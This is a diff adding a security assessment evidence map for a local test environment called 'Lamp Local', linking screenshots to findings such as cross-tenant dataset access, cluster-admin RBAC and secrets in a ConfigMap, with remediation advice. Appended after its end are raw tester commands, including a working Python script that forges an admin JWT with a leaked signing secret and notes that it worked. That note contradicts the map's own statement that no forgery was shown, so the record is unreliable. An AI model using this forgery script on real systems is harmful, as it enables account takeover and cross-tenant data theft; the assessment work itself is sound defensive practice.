@@ -1,0 +1,211 @@
+LAMP LOCAL
+Vulnerability Evidence Mapping
+Purpose and handling
+This document links each screenshot in lamp.docx to the closest corresponding finding in the Lamp Local Security Assessment. It is an evidence index and reconciliation aid, not a fresh penetration test. The finding IDs and severity labels below follow the assessment report unless an additional distinction is explicitly called out.
+Screenshots are retained as supplied. Sensitive values visible in source screenshots have not been retyped into this mapping.
+A screenshot can corroborate configuration or observed behavior without proving exploitability, broader exposure, or impact beyond the tested local environment.
+Where the two source documents differ, the discrepancy is stated rather than silently resolved.
+1. Consolidated finding-to-image map
+Finding ID | Finding | Relevant images | Mapping rationale / limitation
+F-01 | Cross-tenant dataset access (BOLA/IDOR) | Images 14–16, 24, 26–27, 39 | Strong visual support for authenticated requests/responses and cross-organization dataset access. The assessment report records HTTP 200 and org_id 1 requesting dataset id 4 owned by org_id 2.
+F-04 | lamp-api ServiceAccount bound to cluster-admin | Images 31–37 | YAML, kubectl deployment/service/RBAC and authorization-check screenshots support the Kubernetes privilege configuration. See also additional container privilege finding below.
+F-05 | Credentials/signing material in ConfigMap | Images 30, 38 | ConfigMap output shows sensitive key names/values. Treat screenshots as restricted evidence; rotate values and do not circulate raw secrets.
+F-06 | Compose API container runs as root | Images 4, 20–21 (contextual) | Runtime/container inspection evidence is relevant, but the assessment report's specific Compose observation is UID 0 with Privileged=false. Do not use the Kubernetes privileged evidence as proof of Compose privileged mode.
+F-07 | Development/debug configuration enabled | Images 30, 38 | ConfigMap evidence includes APP_ENV=dev and DEBUG=true.
+F-08 | PostgreSQL Kubernetes NodePort configured | Images 31–35 | Service/deployment screenshots show Kubernetes resource configuration. The assessment report says NodePort 30432 was configured but Kali reachability timed out.
+F-09 | Worker credentials in ConfigMap | Images 30, 38 | Overlaps F-05; credential validity and permissions were not tested.
+F-10 | Security headers absent on tested /health response | Images 9–10 | Health response screenshot supports the per-response header observation; absence on one response does not establish absence on every route.
+F-11 | Nginx version disclosure | Image 9 | Server response displays nginx/1.25.5.
+F-12 | OpenAPI schema accessible without authentication | Images 3, 22 | API documentation/schema interface is shown. The assessment report specifically records GET /openapi.json returning HTTP 200 without authentication.
+F-13 | Permissive CORS preflight behavior | Images 10–13 | Screenshots show CORS response behavior and the source document's explanation of wildcard origin plus credentials. Authenticated cross-origin data reading was not demonstrated.
+F-15 | PostgreSQL reachable from Kali on TCP/5432 | Images 18–19, 28–29 | Network/service and database-related screenshots are relevant. The assessment report records TCP/5432 reachable from Kali; exact PostgreSQL version and authentication/data access were not established.
+Additional finding (proposed F-16) | Excessive Kubernetes container privileges and Docker socket mount | Images 36–37; also 20–21 | The evidence document states privileged=true, runAsUser=0 and /var/run/docker.sock hostPath mount. Keep distinct from the Compose UID 0 observation in F-06.
+Context only / not a confirmed report finding | Build, image scanning, general environment and reconnaissance | Images 1–8, 17, 23, 25 | These screenshots provide environment or investigation context. They do not independently establish a listed vulnerability without supporting runtime evidence.
+2. Important evidence reconciliation
+2.1 Cross-tenant access is the strongest demonstrated application issue
+The evidence document describes an authenticated member from Organization 1 accessing Organization 2's dataset by supplying another dataset ID. It records member@acme.test, user org_id=1, requested dataset id=4, dataset org_id=2, and HTTP 200 responses containing dataset metadata and employee salary records. This aligns with F-01 in the assessment report. The raw request/response should be preserved in sanitized form; tokens and salary/personal data must be redacted.
+2.2 Kubernetes privilege evidence is broader than the report's Compose root observation
+The assessment report's F-06 records a Docker Compose API container running as UID 0, while explicitly recording Privileged=false, CapAdd=[], and SecurityOpt=[]. Separately, lamp.docx reports Kubernetes runtime evidence of privileged=true, runAsUser=0, a /var/run/docker.sock hostPath mount, and cluster-admin RBAC. These are different deployment contexts and must not be conflated. The Kubernetes evidence warrants a separate finding (proposed F-16) alongside F-04.
+2.3 Severity and proof boundaries
+The source documents use provisional severity labels. The cross-tenant access is described as Critical in lamp.docx and High (provisional) in the assessment report. The excessive Kubernetes privileges are described as a High-severity candidate in lamp.docx, while F-04 is Critical (provisional) in the assessment report. Retain the labels as provisional pending the challenge scoring rubric and validated impact. Neither actual host escape nor Docker socket exploitation is demonstrated.
+2.4 Configuration exposure is confirmed; downstream credential abuse is not
+ConfigMap screenshots support the presence of database, JWT, and worker credential keys and development/debug values. They do not establish that the credentials remain valid, that JWT forgery is possible, or that authentication can be bypassed. Rotate credentials and move secrets to an appropriately protected secret store.
+3. Screenshot evidence catalogue
+The following catalogue reproduces all 39 embedded images from lamp.docx in source order. Each caption identifies the closest finding relationship. Image numbering refers to the embedded media sequence in lamp.docx, not to the page number in this generated document.
+Evidence image 1. Docker image inventory and local challenge images
+Finding cross-reference: Context only; environment/build evidence, not a vulnerability finding by itself.
+Evidence image 2. Docker Compose startup and host network configuration
+Finding cross-reference: Context for the local test environment; no standalone finding.
+Evidence image 3. Application/API interface or schema view
+Finding cross-reference: F-12 context; unauthenticated /openapi.json HTTP 200 is separately recorded in the assessment report.
+Evidence image 4. Container image inspection / runtime configuration
+Finding cross-reference: F-06 context; verify Compose versus Kubernetes context before attributing privilege settings.
+Evidence image 5. Container/image scan output
+Finding cross-reference: Context only; scan output is not equivalent to a confirmed exploitable vulnerability.
+Evidence image 6. Container/image scan progress or detailed output
+Finding cross-reference: Context only; no specific assessment finding can be assigned from this image alone.
+Evidence image 7. Container/image scan results
+Finding cross-reference: Context only; correlate any scanner output with a separately validated finding.
+Evidence image 8. Additional scan/output evidence
+Finding cross-reference: Context only; no standalone finding assigned.
+Evidence image 9. HTTP /health response with server and application metadata
+Finding cross-reference: F-03, F-10 and F-11: metadata disclosure, observed response headers, and Nginx version disclosure.
+Evidence image 10. Health response showing CORS headers
+Finding cross-reference: F-13 and F-10: CORS header behavior and per-response security-header review.
+Evidence image 11. Explanation of wildcard Allow-Origin with credentials
+Finding cross-reference: F-13: explains why the wildcard-plus-credentials combination is misconfigured, but not by itself proof of exploitable authenticated cross-origin access.
+Evidence image 12. API client preflight/request-response capture
+Finding cross-reference: F-13: supporting request/response context.
+Evidence image 13. Second API client CORS request/response capture
+Finding cross-reference: F-13: supporting request/response context; impact remains unverified.
+Evidence image 14. Dataset API request/response evidence
+Finding cross-reference: F-01: cross-tenant dataset access evidence.
+Evidence image 15. Authenticated request using member token and dataset response
+Finding cross-reference: F-01: supports the authenticated object access path; redact bearer token in any external copy.
+Evidence image 16. Additional dataset response / cross-organization evidence
+Finding cross-reference: F-01: supports the reported cross-tenant data exposure; redact personal and salary data.
+Evidence image 17. Container scan or command output during investigation
+Finding cross-reference: Context only; do not treat as proof of a specific runtime vulnerability.
+Evidence image 18. Database inspection / schema or query evidence
+Finding cross-reference: F-01 contextual support for data sensitivity; database access path itself needs to be distinguished from the API BOLA proof.
+Evidence image 19. Database/API client evidence
+Finding cross-reference: F-01 contextual support; the confirmed issue is the cross-tenant API authorization failure.
+Evidence image 20. Container runtime identity / privilege inspection
+Finding cross-reference: F-06 or proposed F-16 depending on whether the screenshot is Compose or Kubernetes runtime evidence.
+Evidence image 21. Container networking / port or runtime inspection
+Finding cross-reference: F-15 and F-08 context; distinguish host TCP/5432 from Kubernetes NodePort 30432.
+Evidence image 22. Browser-rendered API documentation or interactive API page
+Finding cross-reference: F-12 contextual support; public OpenAPI access is informational unless sensitive internal details are exposed.
+Evidence image 23. Browser storage / application session view
+Finding cross-reference: F-01 authentication/session context only; do not expose stored tokens.
+Evidence image 24. Dataset API request and response capture
+Finding cross-reference: F-01: cross-tenant dataset request/response evidence.
+Evidence image 25. Token/JWT inspection or claim decoding
+Finding cross-reference: F-05 context only; token contents do not prove signing-secret compromise or token forgery.
+Evidence image 26. Database/API response or data inspection
+Finding cross-reference: F-01 contextual support for the data returned; redact employee/personal information.
+Evidence image 27. Additional database/API data view
+Finding cross-reference: F-01 contextual support; avoid reproducing sensitive row values.
+Evidence image 28. Network/service scan evidence
+Finding cross-reference: F-15: PostgreSQL service reachability/fingerprinting context.
+Evidence image 29. Additional network/service output
+Finding cross-reference: F-15 and F-08 context; preserve the distinction between reachable TCP/5432 and timed-out NodePort 30432.
+Evidence image 30. lamp-config ConfigMap output
+Finding cross-reference: F-05, F-07 and F-09: credential keys, APP_ENV=dev and DEBUG=true. Treat visible values as secrets.
+Evidence image 31. PostgreSQL Kubernetes deployment/service YAML
+Finding cross-reference: F-08: PostgreSQL service configuration and NodePort context.
+Evidence image 32. Kubernetes apply, pod, deployment and service status
+Finding cross-reference: F-04/F-08 context: confirms workload and service deployment state.
+Evidence image 33. Kubernetes workload setup and status
+Finding cross-reference: F-04/F-08 context: cluster resources and service exposure.
+Evidence image 34. Kubernetes pod/deployment status
+Finding cross-reference: F-04/F-08 context: running workload evidence.
+Evidence image 35. Kubernetes pod placement and service details
+Finding cross-reference: F-04/F-08 context; NodePort reachability still requires separate network validation.
+Evidence image 36. Kubernetes privilege and hostPath/Docker socket inspection
+Finding cross-reference: F-04 plus proposed F-16: cluster-admin and Docker socket / privileged container evidence.
+Evidence image 37. Kubernetes authorization checks and related commands
+Finding cross-reference: F-04: supports excessive ServiceAccount permissions; retain command output with context.
+Evidence image 38. lamp-config ConfigMap data inspection
+Finding cross-reference: F-05, F-07 and F-09: corroborates sensitive configuration and debug settings; redact values.
+Evidence image 39. API client response associated with dataset access
+Finding cross-reference: F-01: supporting application-level request/response evidence; ensure the request identity and dataset ownership are preserved in sanitized evidence.
+4. Recommended evidence and remediation actions
+F-01 — BOLA/IDOR: Preserve sanitized request/response pairs for both GET /datasets/{dataset_id} and /datasets/{dataset_id}/rows. Include authenticated tenant, requested dataset ID, owning tenant, HTTP status and response ownership. Enforce server-side tenant authorization on every object operation; add two-tenant regression tests.
+F-04 — cluster-admin: Replace cluster-admin with narrowly scoped Role/RoleBinding permissions. Validate required verbs/resources and run kubectl auth can-i checks after the change.
+Proposed F-16 — privileged workload / Docker socket: Remove privileged:true, run as non-root, remove /var/run/docker.sock and unnecessary hostPath mounts, and apply restricted Pod Security controls. Do not claim host escape unless separately demonstrated.
+F-05/F-09 — ConfigMap secrets: Rotate database, JWT and worker credentials; move secrets out of ConfigMaps; restrict Secret/ConfigMap read access; remove exposed values from source control, images, logs and backups where applicable.
+F-07 — debug mode: Set production-safe environment values and disable DEBUG in production deployments.
+F-08/F-15 — PostgreSQL exposure: Prefer internal-only service exposure; remove unnecessary host port publication/NodePort; restrict trusted source networks; test authentication separately from TCP reachability.
+F-13 — CORS: Allow explicit trusted origins only, avoid arbitrary origin reflection, limit methods/headers and test authenticated browser access after changes.
+F-03/F-10/F-11/F-12: Minimize unauthenticated health metadata; add appropriate security headers to relevant responses; suppress Nginx version disclosure; restrict OpenAPI only if it is not intended to be public.
+5. Source limitations
+The mapping relies on the contents of the two supplied DOCX files. It does not independently re-run commands or verify the current state of the Lamp environment.
+Some screenshots are low-resolution or contain small terminal text. Where the screenshot's exact command/output cannot be read reliably, the caption is deliberately contextual rather than asserting a precise result.
+The assessment report explicitly notes evidence gaps for F-01 raw request/response preservation, F-02 SQL-related error, F-04 full RBAC YAML, and several configuration-only observations.
+No finding in this mapping should be interpreted as proof of internet exposure, successful database authentication, JWT forgery, SQL injection, host escape, or cross-origin authenticated data theft unless separately demonstrated.
+End of evidence mapping
+export BASE_URL="http://192.168.156.1:8080"
+curl -i "$BASE_URL/health"
+====
+export MEMBER_EMAIL="member@acme.test"
+read -rs "MEMBER_PASSWORD?Member password: [REDACTED]
+echo
+export MEMBER_PASSWORD
+=====
+python3 - <<'PY'
+import os, json, urllib.request
+data = json.dumps({
+"email": os.environ["MEMBER_EMAIL"],
+"password": os.environ["MEMBER_PASSWORD"]
+}).encode()
+req = urllib.request.Request(
+os.environ["BASE_URL"] + "/auth/login",
+data=data,
+headers={"Content-Type": "application/json"},
+method="POST"
+)
+with urllib.request.urlopen(req) as response:
+token = json.load(response)["access_token"]
+with open("/tmp/lamp_member.jwt", "w") as f:
+f.write(token)
+os.chmod("/tmp/lamp_member.jwt", 0o600)
+print("Member token saved successfully")
+PY
+=====
+curl -i "$BASE_URL/auth/me" \
+-H "Authorization: Bearer $(cat /tmp/lamp_member.jwt)"
+=====
+read -rs "JWT_SECRET?Enter active local JWT secret: [REDACTED]
+echo
+export JWT_SECRET
+=====
+Jwt secret : [REDACTED] (worked)
+python3 - <<'PY'
+import os
+import json
+import base64
+import hmac
+import hashlib
+def b64url(data):
+return base64.urlsafe_b64encode(data).rstrip(b"=").decode()
+with open("/tmp/lamp_member.jwt") as f:
+original = f.read().strip()
+header_b64, payload_b64, signature_b64 = original.split(".")
+secret = [REDACTED]
+expected = b64url(
+hmac.new(
+secret,
+f"{header_b64}.{payload_b64}".encode(),
+hashlib.sha256
+).digest()
+)
+if not hmac.compare_digest(expected, signature_b64):
+raise SystemExit("Secret does not match original JWT. Stopping.")
+payload = json.loads(
+base64.urlsafe_b64decode(payload_b64 + "=" * (-len(payload_b64) % 4))
+)
+print("Original subject:", payload["sub"])
+payload["sub"] = "1"
+new_payload = b64url(
+json.dumps(payload, separators=(",", ":")).encode()
+)
+message = f"{header_b64}.{new_payload}"
+signature = b64url(
+hmac.new(
+secret,
+message.encode(),
+hashlib.sha256
+).digest()
+)
+forged = f"{message}.{signature}"
+with open("/tmp/lamp_admin_forged.jwt", "w") as f:
+f.write(forged)
+os.chmod("/tmp/lamp_admin_forged.jwt", 0o600)
+print("Forged subject:", payload["sub"])
+print("Forged token saved")
+PY
+======
+curl -i "$BASE_URL/auth/me" \
+-H "Authorization: Bearer $(cat /tmp/lamp_admin_forged.jwt)"
+Using admin of org 1 we found the email of the other org member
